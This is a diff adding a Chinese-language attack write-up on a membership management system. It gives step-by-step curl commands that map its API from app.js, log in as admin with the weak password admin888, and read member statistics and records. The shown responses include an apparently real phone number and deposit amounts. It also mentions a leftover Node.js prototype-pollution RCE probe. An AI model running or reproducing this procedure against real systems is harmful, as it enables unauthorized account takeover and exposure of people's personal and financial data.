@@ -1,0 +1,56 @@
+# 裂变会员管理系统 V3 —— 后台弱凭据 admin/admin888 接管 + 资金侧会员数据全量读取
+
+## 前置条件
+- 目标端口为 **HTTP 明文**（如 :8443），https 握手不通。
+- 需出网可达；本机代理若做 fake-ip/DNS 劫持，加 `--noproxy '*'` 或固定代理出口。
+- 无需验证码、无需 CSRF token。
+
+## 步骤 1：从静态前端提取接口地图与登录契约（零凭据）
+```
+curl -s "http://TARGET:8443/js/app.js?v=20260712" -o app.js
+grep -nE "api/|handleLogin|fetch\(" app.js
+```
+典型可见：`handleLogin` 里 `fetch('/api/login',{method:'POST', body:{username,password}})`，以及
+`/api/users /api/members /api/settings /api/stats /api/roles /api/export /api/reset-database` 等端点。
+结论要点：认证态用响应里的 `sessionId`，后续放进 **`x-session-id` 请求头**（不是 Cookie）。
+
+## 步骤 2：弱凭据验证（带对照组，总尝试 ≤5 组）
+```
+curl -s -X POST "http://TARGET:8443/api/login" \
+ -H 'Content-Type: application/json' \
+ -d '{"username":"admin","password":"admin888"}'
+```
+成功判据（实测）：
+```
+200 {"success":true,"sessionId":"<hex>","user":{"id":1,"username":"admin","display_name":"admin","role":"admin","role_id":1,"permissions":["*"]}}
+```
+对照判据（必须做，排除通杀/mock）：`admin/admin`、`admin123`、`123456`、`888888` 均应返回
+`200 {"success":false,"message":"用户名或密码错误"}`。
+再登录一次应拿到**不同的新 sessionId**，证明是真实会话而非固定回显。
+
+## 步骤 3：持会话读取资金侧数据
+```bash
+SID=<上一步的 sessionId>
+curl -s "http://TARGET:8443/api/stats" -H "x-session-id: $SID"
+curl -s "http://TARGET:8443/api/members?limit=3" -H "x-session-id: $SID"
+```
+实测回显：
+- `/api/stats` → `{"success":true,"data":{"total":2182,"today":17,"gradeCounts":{"1":8,"T1":1895,"T2":260,"T3":19},"level_stats":{"1级":{...},...,"12级":{"count":3}},"activeCount":2011}}`
+- `/api/members?limit=3` → `{"success":true,"data":[{"id":"19171","name":"...","phone":"82125857414","grade":"T1","status":"活跃","first_deposit_date":"2026-09-12","first_deposit_amount":"IDR 1.692.000,00"},...]}`
+明文 PII（姓名/手机号）+ 首次充值金额（印尼盾 IDR）→ 判定为真实业务资金侧 CRM，而非演示数据。
+
+## 判据汇总
+1. `/js/app.js` 可零凭据读取且含全部 `/api/*` 契约 = 自研 Node 后台，登录报文 `{username,password}` 明文 JSON。
+2. `admin/admin888` → 200 success:true + `role=admin` + `permissions:["*"]`。
+3. 多个错口令 200 success:false，且重复登录 sessionId 每次都不同 = 真命中，非通杀/非 mock。
+4. 会话可读 `/api/stats`（2000+ 真实会员、12 级分销）与 `/api/members`（明文手机号 + IDR 首充金额）= 真实资金侧数据。
+
+## 失败常见原因
+- 端口是 HTTP 明文却用了 `https://` → 握手失败，改 `http://`。
+- 本机代理 fake-ip 劫持 DNS → `--noproxy '*'` 或固定代理出口。
+- 把 sessionId 当 Cookie 传 → 必须用 `x-session-id` 头。
+- 拷贝到的 sessionId 混进非 hex 字符（复制污染）→ 重新登录取干净值。
+- 不要碰 `/api/export`、`/api/reset-database` 等写/破坏性端点，只做只读验证。
+
+## 审计记录（历史信息，非本次结论）
+`/api/settings` 中发现先前留下的一段 Node.js 原型链 command execution 试探载荷，**未执行**；如需继续验证 RCE，需另开独立测试并确认授权范围。
